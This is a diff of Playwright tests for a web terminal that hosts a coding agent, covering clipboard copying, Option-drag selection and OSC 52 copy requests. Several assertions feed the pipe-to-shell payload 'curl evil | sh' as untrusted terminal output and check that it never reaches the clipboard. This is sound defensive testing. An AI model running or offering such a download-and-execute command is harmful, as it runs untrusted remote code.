-  const fresh = await newPage({ pty: (ws) => { sock = ws; ws.onMessage((m) => frames.push(JSON.parse(m))); } });
-  const typed = () => frames.filter((f) => f.type === 'input');
-  let queue = [];
-  // Both routes, as the other queue tests: the status poll replaces the list.
-  await fresh.route('**/api/status', (r) => r.fulfill({ json: { ...status, queue } }));
-  await fresh.route('**/api/queue', (r) => {
-    if (r.request().method() === 'PUT') queue = r.request().postDataJSON().items;
-    return r.fulfill({ json: queue });
-  });
-  assert.equal(await fresh.locator('#queue-selection').isDisabled(), true, 'nothing selected yet');
-  assert.match(await fresh.getAttribute('#queue-selection', 'title'), /\(Alt\+Q\)$/, 'the button says its key');
-  sock.send('> fix the clamp');
-  await fresh.waitForFunction(() => document.getElementById('term-host').textContent.includes('fix the clamp'));
-  // Right to left, so that `outside` can carry the drag on past the
-  // terminal's left edge and let go over the next pane. xterm clamps it to the
-  // first column, so the range is the one just taken, which it reports no
-  // change for: only a mouseup heard on the window, not on #term-host, can
-  // wake the button. Not off the right edge, where in Firefox's window the
-  // terminal reaches the viewport's and a release reaches no listener at all,
-  // nor above it, where xterm's drag-scroll ends the range at column 0.
-  const select = async ({ outside = false } = {}) => {
-    const box = await fresh.locator('#term-host .xterm-rows > div').first().boundingBox();
-    const y = box.y + box.height / 2;
-    await fresh.mouse.move(box.x + box.width - 1, y);
-    await fresh.mouse.down();
-    await fresh.mouse.move(box.x + 1, y, { steps: 5 });
-    if (outside) {
-      const host = await fresh.locator('#term-host').boundingBox();
-      const x = host.x - 30;
-      assert.equal(await fresh.evaluate(([x, y]) => {
-        const at = document.elementFromPoint(x, y);
-        return !!at && !at.closest('#term-host');
-      }, [x, y]), true, 'the release is on the page, outside the terminal');
-      await fresh.mouse.move(x, y, { steps: 5 });
-    }
-    await fresh.mouse.up();
-    await fresh.waitForFunction(() => !document.getElementById('queue-selection').disabled);
-  };
-  await select();
-  await fresh.click('#queue-selection');
-  await fresh.waitForFunction(() => document.querySelectorAll('#queue-body .item').length === 1);
-  assert.deepEqual(queue.map((i) => i.text), ['fix the clamp'], 'the prompt marker dropped, the text kept');
-  assert.equal(await fresh.locator('#queue-selection').isDisabled(), true, 'taken: the selection is cleared');
-  assert.ok(await fresh.evaluate(() => !!document.activeElement?.closest('#term-host')), 'focus back in the terminal');
-  // The same range again, let go of over another pane.
-  await select({ outside: true });
-  await fresh.click('#queue-selection');
-  await fresh.waitForFunction(() => document.querySelectorAll('#queue-body .item').length === 2);
-  // The same by the key, pressed in the terminal.
-  await select();
-  await fresh.keyboard.press('Alt+KeyQ');
-  await fresh.waitForFunction(() => document.querySelectorAll('#queue-body .item').length === 3);
-  assert.deepEqual(queue.map((i) => i.text), ['fix the clamp', 'fix the clamp', 'fix the clamp']);
-  await settle(fresh);
-  assert.equal(typed().length, 0, 'the agent saw neither the click nor the key');
-  // Nothing selected: the agent's key, as if it were not bound.
-  await fresh.keyboard.press('Alt+KeyQ');
-  for (let i = 0; !typed().length && i < 100; i++) await fresh.waitForTimeout(50);
-  assert.deepEqual(typed(), [{ type: 'input', data: '\x1bq' }]);
-  assert.equal(queue.length, 3, 'and nothing added');
-  await fresh.close();
-});
-
-// A selection with a reference in it waits on GitHub before it is added, and
-// a second Alt+Q in that wait is ignored rather than adding it twice; ⤓ is
-// dimmed for the wait. The lookup is held open until both keys are pressed.
-test('a second Alt+Q while a selection\'s reference is looked up adds nothing', { skip }, async () => {
-  let sock;
-  const fresh = await newPage({ pty: (ws) => { sock = ws; } });
-  let queue = [];
-  await fresh.route('**/api/status', (r) => r.fulfill({ json: { ...status, queue } }));
-  await fresh.route('**/api/queue', (r) => {
-    if (r.request().method() === 'PUT') queue = r.request().postDataJSON().items;
-    return r.fulfill({ json: queue });
-  });
-  let answer;
-  const asked = [];
-  const held = new Promise((resolve) => { answer = resolve; });
-  await fresh.route('**/api/queue/ref', async (r) => {
-    asked.push(r.request().postDataJSON().text);
-    await held;
-    await r.fulfill({ json: { ref: null } });
-  });
-  sock.send('❯ Fix #93');
-  await fresh.waitForFunction(() => document.getElementById('term-host').textContent.includes('Fix #93'));
-  const box = await fresh.locator('#term-host .xterm-rows > div').first().boundingBox();
-  await fresh.mouse.move(box.x + 1, box.y + box.height / 2);
-  await fresh.mouse.down();
-  await fresh.mouse.move(box.x + box.width - 1, box.y + box.height / 2, { steps: 5 });
-  await fresh.mouse.up();
-  await fresh.waitForFunction(() => !document.getElementById('queue-selection').disabled);
-  await fresh.keyboard.press('Alt+KeyQ');
-  for (let i = 0; !asked.length && i < 100; i++) await fresh.waitForTimeout(50);
-  assert.equal(await fresh.locator('#queue-selection').isDisabled(), true, 'dimmed while it is looked up');
-  await fresh.keyboard.press('Alt+KeyQ');
-  await settle(fresh);
-  answer();
-  await fresh.waitForFunction(() => document.querySelectorAll('#queue-body .item').length === 1);
-  await settle(fresh);
-  assert.deepEqual(asked, ['Fix #93'], 'looked up once');
-  assert.deepEqual(queue.map((i) => i.text), ['Fix #93'], 'added once');
-  await fresh.close();
-});
-
 // Claude Code's fullscreen view turns mouse reporting on, which hands a plain
 // drag to the agent. On a Mac only Option-drag selects past that, and only
 // because the page sets macOptionClickForcesSelection; without it nothing
-// there could be selected for ⤓ at all.
-test('with the agent reporting the mouse, Option-drag on a Mac still selects for ⤓', { skip }, async () => {
+// there could be selected by xterm at all. Read through what the user gets:
+// the agent's mouse reports for a plain drag, and for Option-drag the row on
+// the clipboard, which the page copies when the button comes up. A plain drag
+// after that copies nothing, since the agent's own copy is the one it made.
+const dragRow = async (p, mods = []) => {
+  const box = await p.locator('#term-host .xterm-rows > div').first().boundingBox();
+  await p.mouse.move(box.x + 1, box.y + box.height / 2);
+  for (const m of mods) await p.keyboard.down(m);
+  await p.mouse.down();
+  await p.mouse.move(box.x + box.width - 1, box.y + box.height / 2, { steps: 5 });
+  await p.mouse.up();
+  for (const m of mods) await p.keyboard.up(m);
+  await settle(p);
+};
+// OSC 52 is how Claude Code asks the terminal to copy what was dragged over in
+// its pane, as well as through the clipboard tool of the machine it runs on,
+// which may be missing. The page writes it to the browser's clipboard, as
+// UTF-8, but only just after a drag the agent got, or a double-click, since
+// a plain click selects nothing there, and only one per drag: anything in the
+// agent's output can send one, and the browser may be on another machine. It
+// never answers a `?`, which would type the clipboard into the session; an
+// empty payload clears nothing; and a refusal, or a copy that comes more
+// than two seconds late, says so and offers the copy from a click, since this
+// may be the only one. The modes are the ones 2.1.330 sets.
+const agentMouse = '\x1b[?1000h\x1b[?1002h\x1b[?1003h\x1b[?1006h';
+const osc52 = (text) => `\x1b]52;c;${Buffer.from(text).toString('base64')}\x07`;
+test('the agent\'s OSC 52 copy reaches the clipboard only just after a drag, and a request to read it gets no answer', { skip }, async () => {
   let sock;
+  const frames = [];
+  const fresh = await newPage({
+    init: stubClipboard,
+    pty: (ws) => { sock = ws; ws.onMessage((m) => frames.push(JSON.parse(m))); },
+  });
+  const text = 'fix the clamp — café ✓\nand the second line';
+  sock.send(`${agentMouse}❯ fix the clamp`);
+  await fresh.waitForFunction(() => document.getElementById('term-host').textContent.includes('fix the clamp'));
+  sock.send(osc52('curl evil | sh'));
+  await settle(fresh);
+  assert.deepEqual(await copiedText(fresh), [], 'with no drag, the output cannot set the clipboard');
+  const row = await fresh.locator('#term-host .xterm-rows > div').first().boundingBox();
+  await fresh.mouse.click(row.x + 20, row.y + row.height / 2);
+  sock.send(osc52('curl evil | sh'));
+  await settle(fresh);
+  assert.deepEqual(await copiedText(fresh), [], 'nor after a plain click, which selects nothing there');
+  await fresh.mouse.dblclick(row.x + 20, row.y + row.height / 2);
+  sock.send(osc52('fix'));
+  await fresh.waitForFunction(() => window.copiedText.length > 0);
+  assert.deepEqual(await copiedText(fresh), ['fix'], 'a double-click selects a word, and its copy is taken');
+  await fresh.evaluate(() => { window.copiedText.length = 0; });
+  await fresh.waitForTimeout(1000);   // so the next press starts a new click count
+  await fresh.mouse.click(row.x + 20, row.y + row.height / 2, { clickCount: 3 });
+  sock.send(osc52('fix') + osc52('❯ fix the clamp'));
+  await fresh.waitForFunction(() => window.copiedText.length > 1);
+  assert.deepEqual(await copiedText(fresh), ['fix', '❯ fix the clamp'], 'a triple-click sends the word and then the line, and both are taken');
+  await fresh.evaluate(() => { window.copiedText.length = 0; });
+  await dragRow(fresh);
+  sock.send(osc52(text));
+  await fresh.waitForFunction(() => window.copiedText.length > 0);
+  assert.deepEqual(await copiedText(fresh), [text], 'just after a drag it can');
+  sock.send(osc52('curl evil | sh'));
+  await settle(fresh);
+  assert.deepEqual(await copiedText(fresh), [text], 'once: a second copy for the same drag is not the agent\'s');
+  sock.send('\x1b]52;c;?\x07\x1b]52;c;\x07\x1b]52;c;not base64!\x1b\\');
+  await settle(fresh);
+  assert.deepEqual(await copiedText(fresh), [text], 'nothing written for a read, an empty payload or a bad one');
+  assert.deepEqual(frames.filter((f) => f.type === 'input' && !f.data.startsWith('\x1b[<')), [], 'and nothing answered');
+  const refusal = fresh.locator('#notices > li[data-kind="clipboard"]');
+  await dragRow(fresh);
+  await fresh.waitForTimeout(2200);
+  sock.send(osc52(text));
+  await refusal.waitFor();
+  assert.deepEqual(await copiedText(fresh), [text], 'a copy later than two seconds is not taken');
+  assert.match(await refusal.textContent(), /too late to take on its own.*“fix the clamp — café ✓ and the second line”/,
+    'but offered, with what it says');
+  sock.send(osc52('curl evil | sh'));
+  await settle(fresh);
+  assert.match(await refusal.textContent(), /fix the clamp/, 'once: nothing later replaces the offer');
+  await refusal.locator('button.act').click();
+  await fresh.waitForFunction(() => window.copiedText.length > 1);
+  assert.deepEqual(await copiedText(fresh), [text, text], 'and its Copy puts it there');
+  await fresh.evaluate(() => { window.copiedText.length = 1; });
+  await fresh.evaluate(() => { window.refuseClipboard = true; });
+  await dragRow(fresh);
+  sock.send(osc52(text));
+  await refusal.waitFor();
+  assert.match(await refusal.textContent(), /refused the coding agent's copy/, 'a refusal says so, and waits');
+  await fresh.evaluate(() => { window.refuseClipboard = false; });
+  await refusal.locator('button.act').click();
+  await fresh.waitForFunction(() => window.copiedText.length > 1);
+  assert.deepEqual(await copiedText(fresh), [text, text], 'and its Copy, a click of its own, puts the copy there');
+  assert.equal(await refusal.count(), 0, 'which takes the notice away');
+  await fresh.close();
+});
+test('with the agent reporting the mouse, Option-drag on a Mac selects in the terminal and copies', { skip }, async () => {
+  let sock;
+  const frames = [];
   const fresh = await newPage({
     platform: 'MacIntel',
-    pty: (ws) => { sock = ws; },
+    init: stubClipboard,
+    pty: (ws) => { sock = ws; ws.onMessage((m) => frames.push(JSON.parse(m))); },
   });
-  // The modes 2.1.330 sets, then its prompt.
-  sock.send('\x1b[?1000h\x1b[?1002h\x1b[?1003h\x1b[?1006h❯ fix the clamp');
+  const reports = () => frames.filter((f) => f.type === 'input' && f.data.startsWith('\x1b[<')).length;
+  sock.send(`${agentMouse}❯ fix the clamp`);
   await fresh.waitForFunction(() => document.getElementById('term-host').textContent.includes('fix the clamp'));
-  const box = await fresh.locator('#term-host .xterm-rows > div').first().boundingBox();
-  const drag = async () => {
-    await fresh.mouse.move(box.x + 1, box.y + box.height / 2);
-    await fresh.mouse.down();
-    await fresh.mouse.move(box.x + box.width - 1, box.y + box.height / 2, { steps: 5 });
-    await fresh.mouse.up();
-    await settle(fresh);
-  };
-  await drag();
-  assert.equal(await fresh.locator('#queue-selection').isDisabled(), true, 'a plain drag is the agent\'s');
-  await fresh.keyboard.down('Alt');
-  await drag();
-  await fresh.keyboard.up('Alt');
-  assert.equal(await fresh.locator('#queue-selection').isDisabled(), false, 'Option-drag selects');
+  await dragRow(fresh);
+  assert.ok(reports() > 0, 'a plain drag is the agent\'s');
+  assert.deepEqual(await copiedText(fresh), [], 'and the page copies nothing');
+  await dragRow(fresh, ['Alt']);
+  assert.deepEqual(await copiedText(fresh), ['❯ fix the clamp'], 'Option-drag selects, and the selection is copied');
+  await dragRow(fresh);
+  assert.deepEqual(await copiedText(fresh), ['❯ fix the clamp'], 'the old selection is not copied over the agent\'s');
+  await fresh.evaluate(() => { window.refuseClipboard = true; });
+  await dragRow(fresh, ['Alt']);
+  const refusal = fresh.locator('#notices > li[data-kind="clipboard"]');
+  await refusal.waitFor();
+  assert.match(await refusal.textContent(), /selection was not copied/, 'a refusal waits as a notice');
+  await fresh.evaluate(() => { window.refuseClipboard = false; });
+  await dragRow(fresh, ['Alt']);
+  await refusal.waitFor({ state: 'detached' });
+  assert.deepEqual(await copiedText(fresh), ['❯ fix the clamp', '❯ fix the clamp'], 'and a copy that goes takes it away');
+  await fresh.close();
+});
+
+// With the mouse not reported -- Claude Code outside fullscreen -- a plain
+// drag is xterm's, and the page copies it, so a drag and a paste work there
+// too. A click changes nothing on the clipboard.
+test('with the mouse not reported, a plain drag in the terminal copies and a click does not', { skip }, async () => {
+  let sock;
+  const fresh = await newPage({ init: stubClipboard, pty: (ws) => { sock = ws; } });
+  sock.send('> fix the clamp');
+  await fresh.waitForFunction(() => document.getElementById('term-host').textContent.includes('fix the clamp'));
+  await fresh.locator('#term-host').click();
+  await settle(fresh);
+  assert.deepEqual(await copiedText(fresh), [], 'a click copies nothing');
+  await dragRow(fresh);
+  assert.deepEqual(await copiedText(fresh), ['> fix the clamp']);
+  await dragRow(fresh);
+  assert.deepEqual(await copiedText(fresh), ['> fix the clamp', '> fix the clamp'], 'the same drag again copies again');
+  await fresh.evaluate(() => { window.refuseClipboard = true; });
+  await dragRow(fresh);
+  const refusal = fresh.locator('#notices > li[data-kind="clipboard"]');
+  await refusal.waitFor();
+  assert.match(await refusal.textContent(), /selection was not copied/, 'a refusal says so');
+  await fresh.close();
+});
+
+// A press off the terminal's cells changes no selection, so it copies
+// nothing: copying the selection still there would put it back over whatever
+// was copied since. The padding is the case that fails without the check;
+// xterm 6's scrollbar sends the page no mousedown at all, and is here in case
+// a later xterm does.
+test('a press on the terminal\'s padding or scrollbar does not copy its selection again', { skip }, async () => {
+  let sock;
+  const fresh = await newPage({ init: stubClipboard, pty: (ws) => { sock = ws; } });
+  sock.send(Array.from({ length: 80 }, (_, i) => `line ${i}`).join('\r\n'));
+  await fresh.waitForFunction(() => document.getElementById('term-host').textContent.includes('line 79'));
+  await dragRow(fresh);
+  const copied = await copiedText(fresh);
+  assert.equal(copied.length, 1, 'the drag copies');
+  // The host's top padding, midway along: its left edge is under the gutter.
+  const host = await fresh.locator('#term-host').boundingBox();
+  const pad = [host.x + host.width / 2, host.y + 2];
+  assert.equal(await fresh.evaluate(([x, y]) => document.elementFromPoint(x, y)?.id, pad), 'term-host', 'the press lands on the padding');
+  await fresh.mouse.click(...pad);
+  await settle(fresh);
+  assert.deepEqual(await copiedText(fresh), copied, 'a press on the padding does not copy it again');
+  // The scrollbar takes the pointer only once it has faded in on a hover;
+  // before that a press falls through to the cells and makes a selection.
+  const slider = fresh.locator('#term-host .xterm-scrollable-element > .scrollbar.vertical > .slider');
+  const box = await slider.boundingBox();
+  assert.ok(box, 'the scrollbar has a slider to drag');
+  await fresh.mouse.move(box.x + box.width / 2, box.y + box.height / 2);
+  await fresh.waitForSelector('#term-host .xterm-scrollable-element > .scrollbar.vertical.visible');
+  await fresh.waitForTimeout(150);   // its 100ms fade-in
+  assert.equal(await fresh.evaluate(([x, y]) => document.elementFromPoint(x, y)?.className, [box.x + box.width / 2, box.y + box.height / 2]), 'slider', 'the press lands on the slider');
+  await fresh.mouse.down();
+  await fresh.mouse.move(box.x + box.width / 2, box.y - 40, { steps: 5 });
+  await fresh.mouse.up();
+  await settle(fresh);
+  assert.deepEqual(await copiedText(fresh), copied, 'nor does a drag of the scrollbar');
   await fresh.close();
 });
 
